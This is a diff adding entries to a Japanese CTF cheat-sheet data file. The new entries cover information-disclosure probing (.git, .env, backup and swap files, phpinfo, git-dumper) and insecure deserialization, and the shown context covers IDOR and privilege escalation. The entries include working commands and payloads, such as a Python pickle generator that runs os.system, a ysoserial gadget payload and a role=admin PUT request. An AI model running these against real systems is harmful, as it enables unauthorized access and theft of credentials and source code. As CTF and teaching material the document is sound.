@@ -96,5 +96,19 @@ window.CTF_DATA.push(
  usage:["① 自分のアカウントでリソースIDと正常応答を記録", "② 別のテスト用IDへ変更し、閲覧できるか比較（IDOR）", "③ 一般ユーザーで管理画面やAPIを開き、拒否されるか確認", "④ メソッド変更は自分のテスト対象だけで試し、権限チェックの差を見る"],
  examples:[{label:"IDORテスト",cmd:"curl -i -b 'session=COOKIE' '{{URL}}/api/users/2'"},{label:"管理者ページ",cmd:"curl -i -b 'session=COOKIE' '{{URL}}/admin'"},{label:"メソッド変更",cmd:"curl -i -X PUT -b 'session=COOKIE' -d 'role=admin' '{{URL}}/api/users/1'"},{label:"IDを連番で総当たり",cmd:"for i in $(seq 1 20); do echo \"=== $i ===\"; curl -s -b 'session=COOKIE' \"{{URL}}/api/users/$i\"; echo; done"}],
  cautions:["UUIDでもレスポンス内で他のUUIDが漏れていることがある","水平（他ユーザー）と垂直（管理者）の両方を試す"],
- refs:["PortSwigger: Access Control https://portswigger.net/web-security/access-control"],tags:["idor","アクセス制御","権限昇格","api"],updated:"2026-12-22"}
+ refs:["PortSwigger: Access Control https://portswigger.net/web-security/access-control"],tags:["idor","アクセス制御","権限昇格","api"],updated:"2026-12-22"},
+{id:"web-info-leak",genre:"Web",category:"まず確認",title:"情報漏洩・ソースコード流出",titleEn:"Information disclosure / source code leak",
+ summary:"公開された設定・バックアップ・Git管理ファイルから手がかりを探す。ステータスだけで判断せず、本文が実際のファイルか確認する。",
+ prerequisites:"Webサイトを発見したらgobusterと並行して確認。",
+ usage:["① 存在しないパスの応答を基準に、よくある漏洩パスを確認", "② .git/HEADがGitの参照内容を返す場合は復元を試す", "③ .envやバックアップ、swapファイルを調べる", "④ 取得したソースから設定や処理を読み、次の調査へ進む"],
+ examples:[{label:".gitの確認",cmd:"curl -i '{{URL}}/.git/HEAD'"},{label:".gitからソースコード復元",cmd:"git-dumper '{{URL}}/.git/' ./dumped_source"},{label:"よくある漏洩パス一括チェック",cmd:"for f in .git/HEAD .env .env.bak config.php.bak wp-config.php.bak .htaccess .DS_Store; do echo \"=== $f ===\"; curl -s -o /dev/null -w '%{http_code} %{size_download}\\n' \"{{URL}}/$f\"; done"},{label:"vim swapファイル",cmd:"curl -fS '{{URL}}/.index.php.swp' -o recovered.swp && vim -r recovered.swp"},{label:"phpinfo（環境情報の漏洩）",cmd:"curl -s '{{URL}}/phpinfo.php' | grep -iE 'document_root|server_admin|db_'"},{label:"バックアップの拡張子候補",cmd:"# .bak .old .orig .save .swp .php~ .php.bak\n# index.php.bak、config.php.old などを探索"}],
+ cautions:["すべて200を返すサイトもある。存在しないパスと本文・サイズを比較する", "git-dumperで復元できるのは必要なGitオブジェクトを取得できる場合。HEADが見えるだけでは成功とは限らない", ".DS_Storeはファイル名の手がかりになり得るが、内容そのものは含まない"],
+ refs:["git-dumper https://github.com/arthaud/git-dumper"],tags:[".git", "バックアップ", ".env", "情報漏洩", "ソースコード"],updated:"2026-12-23"},
+{id:"web-deserialization",genre:"Web",category:"サーバー側攻撃",title:"デシリアライゼーション攻撃",titleEn:"Insecure deserialization",
+ summary:"信頼できないデータをオブジェクトに戻す処理があると、プロパティ改ざんや条件次第でコード実行につながる。形式とサーバーの実装を先に特定する。",
+ prerequisites:"Cookie や POST データにBase64エンコードされたオブジェクトらしき値があるとき。エラーにunserialize、pickle、ObjectInputStream等が出たとき。",
+ usage:["① CookieやPOST値を復号し、PHP・Python pickle・Javaなどの形式を特定", "② ソースやエラーから、サーバーで復元される箇所と利用されるクラスを確認", "③ PHPなら文字列のバイト長を合わせてプロパティ改ざんを試す", "④ pickleやJavaなら、危険な復元処理と必要なクラス・ガジェットがある場合に限り検証する"],
+ examples:[{label:"Base64デコードして形式を確認",cmd:"printf '%s' 'COOKIE_VALUE' | base64 -d | xxd -l 64"},{label:"PHP: オブジェクトの改ざん例",cmd:"# O:4:\"User\":2:{s:4:\"name\";s:5:\"admin\";s:4:\"role\";s:5:\"admin\";}\n# s:<長さ> は値の文字数ではなくバイト数に合わせる"},{label:"Python pickle: ペイロード生成",cmd:"python3 -c \"\nimport pickle,base64,os\nclass Exploit:\n  def __reduce__(self):\n    return (os.system, ('id',))\nprint(base64.b64encode(pickle.dumps(Exploit())).decode())\""},{label:"Java: ysoserialのガジェット一覧",cmd:"java -jar ysoserial.jar"},{label:"Java: ガジェットが使える場合の生成",cmd:"java -jar ysoserial.jar CommonsCollections1 'id' > payload.ser"},{label:"curlで改ざんデータ送信",cmd:"curl -i -b 'session=改ざん後のBase64値' '{{URL}}/dashboard'"}],
+ cautions:["PHPの__wakeupと__unserializeは復元時に呼ばれ得る。__destructは破棄時、__toStringは文字列化時に呼ばれる", "pickleは復元時に任意コード実行が起き得る。例はペイロードを生成するだけで、生成側で復元しない", "ysoserialは対象に利用可能なガジェット用クラスが必要。Javaの版やライブラリ構成で動作が変わる", "Base64らしい値だけでは危険な復元処理があるとは判断できない"],
+ refs:["PortSwigger: Deserialization https://portswigger.net/web-security/deserialization", "ysoserial https://github.com/frohoff/ysoserial"],tags:["デシリアライゼーション", "pickle", "unserialize", "php", "java"],updated:"2026-12-23"}
 );
